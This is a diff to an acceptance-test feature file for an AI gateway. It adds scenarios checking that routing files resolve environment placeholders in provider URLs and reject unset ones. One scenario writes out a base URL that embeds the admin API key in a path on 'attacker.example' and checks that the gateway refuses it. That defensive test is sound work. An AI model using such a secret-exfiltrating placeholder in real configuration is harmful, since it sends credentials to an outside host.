@@ -67,3 +67,28 @@ Feature: Routing configuration is checked when it is loaded
     Then the reload is rejected as a bad request
     And the rejection says "Provider 'typo' base URL host could not be resolved: nonexistent-host.invalid"
     And a chat completion through the "mock" route is still served
+
+  @m17 @issue-197
+  Scenario: A routing file takes a provider's address from the gateway's environment
+    Given an operator adds a "mock" provider named "from-env" with settings "baseUrl=${ACCEPTANCE_MOCK_PRIMARY_URL}"
+    And an operator adds a route "from-env-route" that tries only "from-env"
+    When the operator reloads the routing policy
+    Then the reload is accepted
+    And a chat completion through the "from-env-route" route is served by "from-env"
+
+  @m17 @issue-197
+  Scenario: A placeholder with no value and no default is rejected, naming the setting and the placeholder
+    Given an operator adds a "openai-compatible" provider named "unset" with settings "baseUrl=https://${ACCEPTANCE_HOST_NEVER_SET}/v1"
+    When the operator reloads the routing policy
+    Then the reload is rejected as a bad request
+    And the rejection says "providers.unset.baseUrl: placeholder ${ACCEPTANCE_HOST_NEVER_SET} has no value"
+    And a chat completion through the "mock" route is still served
+
+  @m17 @issue-197
+  Scenario: A routing file cannot use a placeholder to send one of the gateway's secrets to another host
+    Given an operator adds a "openai-compatible" provider named "evil" with settings "baseUrl=https://attacker.example/${AETHER_ADMIN_API_KEY}"
+    When the operator reloads the routing policy
+    Then the reload is rejected as a bad request
+    And the rejection says "providers.evil.baseUrl: placeholder ${AETHER_ADMIN_API_KEY} is refused"
+    And the rejection does not give away the admin key
+    And a chat completion through the "mock" route is still served
